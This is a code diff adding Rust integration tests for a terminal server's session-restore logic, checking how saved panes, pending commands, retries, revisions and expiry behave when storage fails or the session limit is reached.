+    wait_for("the session", || stored(&store).contains(&"47".repeat(16)));
+    fs::set_permissions(&state, fs::Permissions::from_mode(0o500))?;
+    send(&mut terminal, STOP, &[])?;
+    let failed = receive_end(&mut terminal)?;
+    assert!(String::from_utf8_lossy(&failed).contains("Try again"), "{}", String::from_utf8_lossy(&failed));
+    // The shell is still there to stop again.
+    let mut again = attach(&owner)?;
+    expect_ready(&mut again)?;
+    fs::set_permissions(&state, fs::Permissions::from_mode(0o700))?;
+    send(&mut again, STOP, &[])?;
+    assert_eq!(receive_end(&mut again)?, b"Terminal session stopped");
+    assert!(!stored(&store).contains(&"47".repeat(16)));
+    Ok(())
+}
+
+/// The saved pane, parsed. A store that vanished, or one that lost the pane, is not a pane whose
+/// command is finished.
+fn pane_spec(store: &Path) -> Option<serde_json::Value> {
+    let value: serde_json::Value = serde_json::from_str(&stored(store)).ok()?;
+    value["sessions"]
+        .as_array()?
+        .iter()
+        .find(|spec| spec["session"] == "47".repeat(16))
+        .cloned()
+}
+
+fn assert_pane_finished(store: &Path) {
+    let spec = pane_spec(store).expect("the pane must still be saved");
+    assert!(spec.get("completed_command").is_some(), "its completion is recorded: {spec}");
+    assert!(spec.get("command").is_none(), "and nothing is left pending: {spec}");
+}
+
+fn launch_ids(owner: &Owner, directory: &Path, session: u8, client: u8) -> io::Result<UnixStream> {
+    let shell = integrated_env(owner)?;
+    let mut socket = owner.connect()?;
+    let mut payload = [[session; 16], [client; 16]].concat();
+    payload.extend(
+        format!(
+            r#"{{"shell":"/bin/sh","arguments":["-i"],"cwd":"{}","environment":{{"MYTERM_TEST":"kept"{shell}}}}}"#,
+            directory.display()
+        )
+        .as_bytes(),
+    );
+    send(&mut socket, LAUNCH, &payload)?;
+    expect_ready(&mut socket)?;
+    Ok(socket)
+}
+
+#[test]
+fn a_pane_that_waits_for_room_keeps_its_place_and_its_retry() -> io::Result<()> {
+    let directory = TestDirectory::new()?;
+    let store = directory.0.join("restore.json");
+    {
+        let owner = Owner::start(&directory.0, "first", &store, false)?;
+        let _a = launch_ids(&owner, &directory.0, 71, 72)?;
+        let _b = launch_ids(&owner, &directory.0, 81, 82)?;
+        wait_for("both panes", || {
+            stored(&store).contains(&"47".repeat(16)) && stored(&store).contains(&"51".repeat(16))
+        });
+    }
+    // Room for one shell only. The other is not dropped from the saved state, is not "missing",
+    // and is started once there is room.
+    let server = Server::bind(&directory.0.join("second"), |_| Ok(()), Shell::for_test())?
+        .with_restore_store(store.clone())
+        .with_run_directory(directory.0.clone())
+        .with_restore_timing(fast_timing())
+        .with_session_limit(1);
+    let owner = Owner::run(directory.0.join("second"), server, true)?;
+    let mut live = None;
+    let mut waiting = None;
+    for (session, client) in [(71u8, 72u8), (81, 82)] {
+        let mut socket = owner.connect()?;
+        send(&mut socket, VIEW_ATTACH, &[[session; 16], [client; 16]].concat())?;
+        let (kind, payload) = receive(&mut socket)?;
+        if kind == READY {
+            live = Some((session, client, socket));
+        } else {
+            assert_eq!(kind, END);
+            assert_eq!(payload, crate::server::RESTORE_UNAVAILABLE.as_bytes(), "waiting, not missing");
+            waiting = Some((session, client));
+        }
+    }
+    let (live_session, live_client, mut live_socket) = live.expect("one pane is live");
+    let (waiting_session, waiting_client) = waiting.expect("the other pane waits for room");
+    assert!(
+        stored(&store).contains(&"47".repeat(16)) && stored(&store).contains(&"51".repeat(16)),
+        "neither is dropped from the saved state"
+    );
+    // Stopping the live pane makes room, and the waiting one is started by the retry.
+    let _ = (live_session, live_client);
+    receive(&mut live_socket)?; // its control state
+    send(&mut live_socket, STOP, &[])?;
+    assert_eq!(receive_end(&mut live_socket)?, b"Terminal session stopped");
+    wait_for("the waiting pane to start", || {
+        owner
+            .connect()
+            .and_then(|mut socket| {
+                send(&mut socket, VIEW_ATTACH, &[[waiting_session; 16], [waiting_client; 16]].concat())?;
+                receive(&mut socket)
+            })
+            .is_ok_and(|(kind, _)| kind == READY)
+    });
+    Ok(())
+}
+
+#[test]
+fn a_command_already_saved_under_one_identity_runs_under_that_identity() -> io::Result<()> {
+    let directory = TestDirectory::new()?;
+    let work = work_directory(&directory)?;
+    let store = directory.0.join("restore.json");
+    let owner = Owner::start(&directory.0, "first", &store, false)?;
+    let _terminal = launch(&owner, &work)?;
+    assert_eq!(
+        set_restore(&owner, r#"{"command":"echo x >> runs","rearm":"r1","revision":1}"#)?,
+        b"Terminal restore saved"
+    );
+    // A later request asks for it to run, without naming the run again.
+    assert_eq!(
+        set_restore(&owner, r#"{"command":"echo x >> runs","run":true,"revision":2}"#)?,
+        b"Terminal restore saved"
+    );
+    wait_for("the command", || runs(&work, "runs") == 1);
+    wait_for("the run to be recorded", || {
+        pane_spec(&store).is_some_and(|spec| spec.get("completed_command").is_some())
+    });
+    let spec = pane_spec(&store).expect("pane");
+    assert_eq!(spec["completed_rearm"], "r1", "the run finished under the identity it was saved with");
+    assert!(spec.get("command").is_none(), "so nothing stays pending to run again");
+    Ok(())
+}
+
+#[test]
+fn a_failed_clear_leaves_the_pending_command_and_is_not_saved_later() -> io::Result<()> {
+    use std::os::unix::fs::{DirBuilderExt, PermissionsExt};
+    let directory = TestDirectory::new()?;
+    let state = directory.0.join("state");
+    fs::DirBuilder::new().mode(0o700).create(&state)?;
+    let store = state.join("restore.json");
+    let owner = Owner::start(&directory.0, "first", &store, false)?;
+    let _terminal = launch(&owner, &directory.0)?;
+    assert_eq!(set_restore(&owner, r#"{"command":"echo keep","revision":1}"#)?, b"Terminal restore saved");
+    wait_for("the command", || stored(&store).contains("echo keep"));
+    fs::set_permissions(&state, fs::Permissions::from_mode(0o500))?;
+    let reply = set_restore(&owner, r#"{"revision":2}"#)?;
+    assert_ne!(reply, b"Terminal restore saved".to_vec(), "the client was told it failed");
+    // The periodic writer gets its chances, now and once storage is back.
+    thread::sleep(Duration::from_millis(500));
+    fs::set_permissions(&state, fs::Permissions::from_mode(0o700))?;
+    thread::sleep(Duration::from_millis(700));
+    assert!(stored(&store).contains("echo keep"), "the failed clear was never persisted");
+    Ok(())
+}
+
+#[test]
+fn a_completed_reply_is_only_given_once_the_completion_is_on_disk() -> io::Result<()> {
+    use std::os::unix::fs::{DirBuilderExt, PermissionsExt};
+    let directory = TestDirectory::new()?;
+    let work = work_directory(&directory)?;
+    let state = directory.0.join("state");
+    fs::DirBuilder::new().mode(0o700).create(&state)?;
+    let store = state.join("restore.json");
+    let owner = Owner::start(&directory.0, "first", &store, false)?;
+    let _terminal = launch(&owner, &work)?;
+    // The command finishes only when told to, which is after storage has gone, so nothing can be
+    // saved ahead of that.
+    let command = "echo s > started; while [ ! -e go ]; do sleep 0.05; done; echo x >> runs";
+    assert_eq!(
+        set_restore(&owner, &format!(r#"{{"command":"{command}","run":true,"rearm":"run-1","revision":1}}"#))?,
+        b"Terminal restore saved"
+    );
+    wait_for("the run to start", || work.join("started").exists());
+    fs::set_permissions(&state, fs::Permissions::from_mode(0o500))?;
+    fs::write(work.join("go"), "")?;
+    wait_for("the run to finish", || runs(&work, "runs") == 1);
+    thread::sleep(Duration::from_millis(500));
+    let repeat = format!(r#"{{"command":"{command}","rearm":"run-1","revision":2}}"#);
+    assert_ne!(
+        set_restore(&owner, &repeat)?,
+        b"Terminal restore completed".to_vec(),
+        "not told it is finished while a restart could still run it again"
+    );
+    fs::set_permissions(&state, fs::Permissions::from_mode(0o700))?;
+    wait_for("the completion to reach disk", || {
+        pane_spec(&store).is_some_and(|spec| spec.get("completed_command").is_some())
+    });
+    assert_eq!(set_restore(&owner, &repeat)?, b"Terminal restore completed");
+    Ok(())
+}
+
+#[test]
+fn a_restore_retry_that_cannot_read_the_state_keeps_waiting_panes_and_tries_again() -> io::Result<()> {
+    let directory = TestDirectory::new()?;
+    let store = directory.0.join("restore.json");
+    {
+        let owner = Owner::start(&directory.0, "first", &store, false)?;
+        let _a = launch_ids(&owner, &directory.0, 71, 72)?;
+        let _b = launch_ids(&owner, &directory.0, 81, 82)?;
+        wait_for("both panes", || {
+            stored(&store).contains(&"47".repeat(16)) && stored(&store).contains(&"51".repeat(16))
+        });
+    }
+    let mut server = Server::bind(&directory.0.join("second"), |_| Ok(()), Shell::for_test())?
+        .with_restore_store(store.clone())
+        .with_run_directory(directory.0.clone())
+        .with_restore_timing(fast_timing())
+        .with_session_limit(1);
+    server.restore_saved_sessions();
+    server.persist_restore_state(true);
+    // The first two reads after startup fail, as they would if the state were briefly unreadable.
+    server.fail_next_restore_loads(2);
+    let owner = Owner::run(directory.0.join("second"), server, false)?;
+    let attach_pane = |session: u8, client: u8| -> io::Result<(u8, Vec<u8>, UnixStream)> {
+        let mut socket = owner.connect()?;
+        send(&mut socket, VIEW_ATTACH, &[[session; 16], [client; 16]].concat())?;
+        let (kind, payload) = receive(&mut socket)?;
+        Ok((kind, payload, socket))
+    };
+    let (first, second) = (attach_pane(71, 72)?, attach_pane(81, 82)?);
+    let (mut live, waiting) = if first.0 == READY { (first, (81u8, 82u8)) } else { (second, (71, 72)) };
+    receive(&mut live.2)?;
+    send(&mut live.2, STOP, &[])?;
+    receive_end(&mut live.2)?;
+    // Through the failed reads the pane is only ever "waiting", never "gone", and it starts.
+    wait_for("the pane to start once the state can be read", || {
+        let (kind, payload, _) = attach_pane(waiting.0, waiting.1).expect("attach");
+        assert!(
+            kind == READY || payload == crate::server::RESTORE_UNAVAILABLE.as_bytes(),
+            "waiting is the only other answer: {:?}",
+            String::from_utf8_lossy(&payload)
+        );
+        kind == READY
+    });
+    Ok(())
+}
+
+#[test]
+fn a_waiting_pane_that_expires_is_not_written_back() -> io::Result<()> {
+    let directory = TestDirectory::new()?;
+    let store = directory.0.join("restore.json");
+    {
+        let owner = Owner::start(&directory.0, "first", &store, false)?;
+        let _a = launch_ids(&owner, &directory.0, 71, 72)?;
+        let _b = launch_ids(&owner, &directory.0, 81, 82)?;
+        wait_for("both panes", || {
+            stored(&store).contains(&"47".repeat(16)) && stored(&store).contains(&"51".repeat(16))
+        });
+    }
+    let server = Server::bind(&directory.0.join("second"), |_| Ok(()), Shell::for_test())?
+        .with_restore_store(store.clone())
+        .with_run_directory(directory.0.clone())
+        .with_restore_timing(slow_retry())
+        .with_session_limit(1);
+    let owner = Owner::run(directory.0.join("second"), server, true)?;
+    let mut live = None;
+    let mut waiting = None;
+    for (session, client) in [(71u8, 72u8), (81, 82)] {
+        let mut socket = owner.connect()?;
+        send(&mut socket, VIEW_ATTACH, &[[session; 16], [client; 16]].concat())?;
+        let (kind, _) = receive(&mut socket)?;
+        if kind == READY { live = Some(socket) } else { waiting = Some(hex_of(session)) }
+    }
+    let mut live = live.expect("a live pane");
+    let waiting = waiting.expect("a waiting pane");
+    receive(&mut live)?;
+    send(&mut live, STOP, &[])?;
+    receive_end(&mut live)?;
+    // Room has appeared, and before the retry reads the file, the waiting pane's saved age is
+    // found to have run out. (The owner's own copy is the authority until its next read, so the
+    // file is edited after the stop's save and before the retry.)
+    let mut value: serde_json::Value = serde_json::from_str(&stored(&store)).expect("json");
+    for spec in value["sessions"].as_array_mut().expect("sessions") {
+        if spec["session"] == waiting.as_str() {
+            spec["saved_at"] = serde_json::json!(1);
+        }
+    }
+    fs::write(&store, value.to_string())?;
+    wait_for("the expired pane to leave the saved state", || {
+        !stored(&store).contains(&waiting)
+    });
+    Ok(())
+}
+
+fn slow_retry() -> RestoreTiming {
+    RestoreTiming {
+        restore_retry: Duration::from_secs(2),
+        ..fast_timing()
+    }
+}
+
+fn hex_of(byte: u8) -> String {
+    format!("{byte:02x}").repeat(16)
+}
+
+#[test]
+fn a_revision_that_could_not_be_saved_does_not_make_later_ones_stale() -> io::Result<()> {
+    use std::os::unix::fs::{DirBuilderExt, PermissionsExt};
+    let directory = TestDirectory::new()?;
+    let state = directory.0.join("state");
+    fs::DirBuilder::new().mode(0o700).create(&state)?;
+    let store = state.join("restore.json");
+    let owner = Owner::start(&directory.0, "first", &store, false)?;
+    let _terminal = launch(&owner, &directory.0)?;
+    wait_for("the session", || stored(&store).contains(&"47".repeat(16)));
+    fs::set_permissions(&state, fs::Permissions::from_mode(0o500))?;
+    let failed = set_restore(&owner, r#"{"command":"echo five","revision":5}"#)?;
+    fs::set_permissions(&state, fs::Permissions::from_mode(0o700))?;
+    assert_ne!(failed, b"Terminal restore saved".to_vec());
+    // A lower revision after the failure is still the newest thing that was actually saved.
+    assert_eq!(
+        set_restore(&owner, r#"{"command":"echo three","revision":3}"#)?,
+        b"Terminal restore saved"
+    );
+    assert!(stored(&store).contains("echo three"), "it was applied, not ignored as stale");
+    Ok(())
+}
